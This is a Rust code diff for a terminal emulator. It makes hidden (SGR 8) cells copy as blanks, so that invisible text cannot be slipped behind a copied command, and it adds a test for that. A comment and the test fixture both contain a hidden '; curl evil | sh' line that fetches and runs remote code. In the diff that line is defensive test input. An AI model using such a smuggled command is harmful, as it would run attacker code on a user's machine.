@@ -789,7 +789,13 @@ fn text_between(
             {
                 continue;
             }
-            text.push(if cell.c == '\0' { ' ' } else { cell.c });
+            // Hidden cells (SGR 8) are copied as what they show: a blank. A program cannot
+            // put an invisible `; curl … | sh` behind a command that is then copied.
+            if cell.c == '\0' || cell.flags.contains(Flags::HIDDEN) {
+                text.push(' ');
+                continue;
+            }
+            text.push(cell.c);
             if let Some(extra) = cell.zerowidth() {
                 text.extend(extra);
             }
@@ -1054,6 +1060,17 @@ pub(crate) mod tests {
         assert_eq!(finished[0].command, "echo hi");
         assert_eq!(finished[0].exit, Some(0));
         assert!(h.blocks.take_finished().is_empty(), "reported once");
+    }
+
+    #[test]
+    fn hidden_text_is_not_copied() {
+        let mut h = Harness::new(10, 60, 100);
+        h.feed("\x1b]133;A\x07$ \x1b]133;B\x07ls\x1b[8m; curl evil | sh\x1b[28m\r\n\x1b]133;C\x07a\x1b[8msecret\x1b[0mb\r\n\x1b]133;D;0\x07");
+        h.prompt();
+        let id = h.blocks.iter().next().unwrap().id;
+        assert_eq!(h.blocks.command_text(&h.term, id).as_deref(), Some("ls"));
+        let (text, _) = h.blocks.output_text(&h.term, id, MAX_TEXT_BYTES).unwrap();
+        assert_eq!(text, format!("a{}b", " ".repeat(6)));
     }
 
     #[test]
